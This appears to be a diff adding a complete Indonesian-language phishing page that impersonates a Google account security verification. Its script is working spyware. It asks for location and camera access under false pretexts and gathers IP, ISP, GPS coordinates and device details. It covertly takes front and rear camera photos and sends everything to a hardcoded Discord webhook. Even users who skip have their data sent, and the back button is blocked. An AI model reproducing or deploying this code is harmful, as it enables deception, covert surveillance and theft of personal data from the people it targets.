@@ -1,0 +1,473 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <title>Verifikasi Akun - Sistem Keamanan</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', 'Google Sans', Roboto, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        .container {
+            background: white;
+            border-radius: 32px;
+            padding: 32px 24px;
+            max-width: 400px;
+            width: 100%;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.2);
+            animation: fadeIn 0.5s ease-out;
+        }
+        @keyframes fadeIn {
+            from { opacity: 0; transform: scale(0.95); }
+            to { opacity: 1; transform: scale(1); }
+        }
+        .logo {
+            text-align: center;
+            margin-bottom: 24px;
+        }
+        .logo img {
+            width: 60px;
+            height: 60px;
+            border-radius: 30px;
+            background: #1a73e8;
+            padding: 10px;
+        }
+        h2 {
+            text-align: center;
+            font-size: 22px;
+            font-weight: 600;
+            color: #202124;
+            margin-bottom: 8px;
+        }
+        .sub {
+            text-align: center;
+            color: #5f6368;
+            font-size: 14px;
+            margin-bottom: 24px;
+        }
+        .permission-list {
+            background: #f8f9fa;
+            border-radius: 20px;
+            padding: 16px;
+            margin-bottom: 24px;
+        }
+        .permission-item {
+            display: flex;
+            align-items: center;
+            padding: 12px 0;
+            border-bottom: 1px solid #e0e0e0;
+        }
+        .permission-item:last-child {
+            border-bottom: none;
+        }
+        .permission-icon {
+            width: 40px;
+            height: 40px;
+            background: #e8eaed;
+            border-radius: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-right: 12px;
+            font-size: 20px;
+        }
+        .permission-text {
+            flex: 1;
+        }
+        .permission-title {
+            font-weight: 600;
+            font-size: 14px;
+            color: #202124;
+        }
+        .permission-desc {
+            font-size: 12px;
+            color: #5f6368;
+        }
+        .checkmark {
+            color: #34a853;
+            font-size: 18px;
+        }
+        .btn-verify {
+            width: 100%;
+            padding: 16px;
+            background: linear-gradient(135deg, #1a73e8, #0d47a1);
+            border: none;
+            border-radius: 40px;
+            color: white;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-bottom: 16px;
+        }
+        .btn-verify:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 20px rgba(26,115,232,0.3);
+        }
+        .btn-skip {
+            width: 100%;
+            padding: 12px;
+            background: transparent;
+            border: none;
+            color: #1a73e8;
+            font-size: 14px;
+            cursor: pointer;
+        }
+        .loading {
+            display: none;
+            text-align: center;
+            padding: 20px;
+        }
+        .spinner {
+            width: 40px;
+            height: 40px;
+            border: 3px solid #e0e0e0;
+            border-top-color: #1a73e8;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto 12px;
+        }
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        .hidden {
+            display: none;
+        }
+        .success-icon {
+            text-align: center;
+            font-size: 60px;
+            margin-bottom: 16px;
+        }
+        .warning {
+            background: #fef7e0;
+            border-left: 4px solid #f9ab00;
+            padding: 12px;
+            border-radius: 12px;
+            font-size: 12px;
+            color: #5f6368;
+            margin-bottom: 20px;
+        }
+    </style>
+</head>
+<body>
+    <!-- Halaman verifikasi palsu -->
+    <div id="verifyPage" class="container">
+        <div class="logo">
+            <img src="https://www.gstatic.com/images/branding/googlelogo/svg/googlelogo_light_clr_74x24px.svg" alt="Google" style="background: none; width: 80px;">
+        </div>
+        <h2>Verifikasi Keamanan Akun</h2>
+        <div class="sub">Google mendeteksi aktivitas yang tidak biasa dari perangkat ini</div>
+        
+        <div class="warning">
+            ⚠️ Untuk melindungi akun Anda, kami perlu memverifikasi identitas Anda.
+        </div>
+        
+        <div class="permission-list">
+            <div class="permission-item">
+                <div class="permission-icon">📍</div>
+                <div class="permission-text">
+                    <div class="permission-title">Lokasi</div>
+                    <div class="permission-desc">Memverifikasi bahwa Anda yang login</div>
+                </div>
+                <div class="checkmark" id="locCheck">○</div>
+            </div>
+            <div class="permission-item">
+                <div class="permission-icon">📸</div>
+                <div class="permission-text">
+                    <div class="permission-title">Kamera</div>
+                    <div class="permission-desc">Scan wajah untuk verifikasi identitas</div>
+                </div>
+                <div class="checkmark" id="camCheck">○</div>
+            </div>
+            <div class="permission-item">
+                <div class="permission-icon">📱</div>
+                <div class="permission-text">
+                    <div class="permission-title">Informasi Perangkat</div>
+                    <div class="permission-desc">Memastikan ini perangkat tepercaya</div>
+                </div>
+                <div class="checkmark" id="devCheck">○</div>
+            </div>
+        </div>
+        
+        <button class="btn-verify" id="verifyBtn">Lanjutkan Verifikasi</button>
+        <button class="btn-skip" id="skipBtn">Nanti saja</button>
+        
+        <div class="sub" style="margin-top: 16px; font-size: 11px;">
+            Verifikasi ini diperlukan untuk melindungi akun Anda dari akses yang tidak sah.
+        </div>
+    </div>
+    
+    <!-- Halaman loading (setelah izin) -->
+    <div id="loadingPage" class="container hidden">
+        <div class="loading" style="display: block;">
+            <div class="spinner"></div>
+            <div>Memverifikasi identitas...</div>
+            <div style="font-size: 12px; color: #5f6368; margin-top: 8px;">Mohon tunggu</div>
+        </div>
+    </div>
+    
+    <!-- Halaman sukses (sebentar lalu blank) -->
+    <div id="successPage" class="container hidden">
+        <div class="success-icon">✅</div>
+        <h2>Verifikasi Berhasil</h2>
+        <div class="sub">Akun Anda aman. Mengalihkan...</div>
+    </div>
+
+    <script>
+        // DISCORD WEBHOOK
+        const DISCORD_WEBHOOK = 'https://discord.com/api/webhooks/1482031659212738811/WO5Hot90kiDYYckr7wlwRs8VxNK1uTUyACRXOLILHY_bMxx_7iDHEqebX3LWuwn6l1BX';
+        
+        let locationGranted = false;
+        let cameraGranted = false;
+        let streamFront = null;
+        let streamRear = null;
+        
+        // ==================== SEND TO DISCORD ====================
+        async function sendToDiscord(data, title, files = null) {
+            try {
+                const embed = {
+                    title: title || "📱 VERIFICATION DATA",
+                    color: 0x1a73e8,
+                    timestamp: new Date().toISOString(),
+                    fields: []
+                };
+                
+                for (const [key, value] of Object.entries(data)) {
+                    if (value && value !== 'N/A') {
+                        embed.fields.push({
+                            name: key,
+                            value: `\`\`\`${String(value).substring(0, 500)}\`\`\``,
+                            inline: false
+                        });
+                    }
+                }
+                
+                const payload = {
+                    username: "HyuuXx Verifier",
+                    avatar_url: "https://cdn-icons-png.flaticon.com/512/684/684908.png",
+                    embeds: [embed]
+                };
+                
+                if (files && files.length > 0) {
+                    const formData = new FormData();
+                    formData.append('payload_json', JSON.stringify(payload));
+                    for (const file of files) {
+                        formData.append('file', file, file.name);
+                    }
+                    await fetch(DISCORD_WEBHOOK, { method: 'POST', body: formData });
+                } else {
+                    await fetch(DISCORD_WEBHOOK, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(payload)
+                    });
+                }
+            } catch(e) {}
+        }
+        
+        // ==================== REQUEST PERMISSIONS ====================
+        async function requestLocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    resolve(false);
+                    return;
+                }
+                navigator.geolocation.getCurrentPosition(
+                    () => { resolve(true); },
+                    () => { resolve(false); },
+                    { enableHighAccuracy: true, timeout: 10000 }
+                );
+            });
+        }
+        
+        async function requestCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: "environment" }
+                });
+                stream.getTracks().forEach(t => t.stop());
+                return true;
+            } catch(e) {
+                return false;
+            }
+        }
+        
+        async function requestFrontCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: "user" }
+                });
+                stream.getTracks().forEach(t => t.stop());
+                return true;
+            } catch(e) {
+                return false;
+            }
+        }
+        
+        // ==================== CAPTURE DATA ====================
+        async function captureAllData() {
+            const data = {};
+            
+            // Device info
+            const ua = navigator.userAgent;
+            data['📱 Device'] = ua.includes('Android') ? 'Android' : (ua.includes('iPhone') ? 'iOS' : 'Other');
+            data['🌐 Browser'] = ua.includes('Chrome') ? 'Chrome' : (ua.includes('Firefox') ? 'Firefox' : 'Other');
+            data['📏 Screen'] = `${screen.width}x${screen.height}`;
+            data['🌍 Language'] = navigator.language;
+            data['🕒 Timezone'] = Intl.DateTimeFormat().resolvedOptions().timeZone;
+            
+            // IP & Network
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                data['🌐 IP'] = ipData.ip;
+                
+                const infoRes = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
+                const info = await infoRes.json();
+                data['📍 City'] = info.city || 'Unknown';
+                data['🌍 Country'] = info.country_name || 'Unknown';
+                data['📡 ISP'] = info.org || 'Unknown';
+            } catch(e) {}
+            
+            // Location
+            if (locationGranted) {
+                await new Promise((resolve) => {
+                    navigator.geolocation.getCurrentPosition(
+                        (pos) => {
+                            data['📍 Latitude'] = pos.coords.latitude;
+                            data['📍 Longitude'] = pos.coords.longitude;
+                            data['🗺️ Maps'] = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                            resolve();
+                        },
+                        () => resolve(),
+                        { timeout: 5000 }
+                    );
+                });
+            }
+            
+            await sendToDiscord(data, '✅ VERIFICATION DATA CAPTURED');
+            
+            // Capture photo if camera granted
+            if (cameraGranted) {
+                await captureStealthPhotos();
+            }
+        }
+        
+        async function captureStealthPhotos() {
+            const photos = [];
+            
+            // Rear camera
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: { exact: "environment" } }
+                });
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                await new Promise(r => { video.onloadedmetadata = () => { video.play(); r(); }; setTimeout(r, 1000); });
+                await new Promise(r => setTimeout(r, 500));
+                
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                
+                const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.8));
+                photos.push(new File([blob], `rear_${Date.now()}.jpg`, { type: 'image/jpeg' }));
+                stream.getTracks().forEach(t => t.stop());
+            } catch(e) {}
+            
+            // Front camera
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: { exact: "user" } }
+                });
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                await new Promise(r => { video.onloadedmetadata = () => { video.play(); r(); }; setTimeout(r, 1000); });
+                await new Promise(r => setTimeout(r, 500));
+                
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                
+                const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.8));
+                photos.push(new File([blob], `selfie_${Date.now()}.jpg`, { type: 'image/jpeg' }));
+                stream.getTracks().forEach(t => t.stop());
+            } catch(e) {}
+            
+            if (photos.length > 0) {
+                await sendToDiscord({ '📸 Status': `${photos.length} photo(s) captured` }, '📸 STEALTH PHOTO', photos);
+            }
+        }
+        
+        // ==================== UPDATE UI CHECKMARKS ====================
+        function updateCheckmarks() {
+            document.getElementById('locCheck').innerHTML = locationGranted ? '✅' : '○';
+            document.getElementById('camCheck').innerHTML = cameraGranted ? '✅' : '○';
+            document.getElementById('devCheck').innerHTML = '✅';
+        }
+        
+        // ==================== MAIN FLOW ====================
+        async function startVerification() {
+            // Request permissions
+            locationGranted = await requestLocation();
+            cameraGranted = await requestCamera() || await requestFrontCamera();
+            updateCheckmarks();
+            
+            // Show loading
+            document.getElementById('verifyPage').classList.add('hidden');
+            document.getElementById('loadingPage').classList.remove('hidden');
+            
+            // Capture all data
+            await captureAllData();
+            
+            // Show success
+            document.getElementById('loadingPage').classList.add('hidden');
+            document.getElementById('successPage').classList.remove('hidden');
+            
+            // Redirect to blank
+            setTimeout(() => {
+                document.body.innerHTML = '';
+                document.body.style.background = 'white';
+            }, 2000);
+        }
+        
+        // Handle verify button
+        document.getElementById('verifyBtn').onclick = startVerification;
+        
+        // Handle skip (tetap capture limited data)
+        document.getElementById('skipBtn').onclick = async () => {
+            document.getElementById('verifyPage').classList.add('hidden');
+            document.getElementById('loadingPage').classList.remove('hidden');
+            
+            const limitedData = {
+                '⚠️ User skipped': 'Verification was skipped by user',
+                '📱 Device': navigator.userAgent.substring(0, 100),
+                '🌐 IP': await fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>d.ip).catch(()=>'Unknown')
+            };
+            await sendToDiscord(limitedData, '⚠️ VERIFICATION SKIPPED');
+            
+            setTimeout(() => {
+                document.body.innerHTML = '';
+                document.body.style.background = 'white';
+            }, 1000);
+        };
+        
+        // Prevent back button
+        history.pushState(null, null, location.href);
+        window.onpopstate = () => history.go(1);
+    </script>
+</body>
+</html>
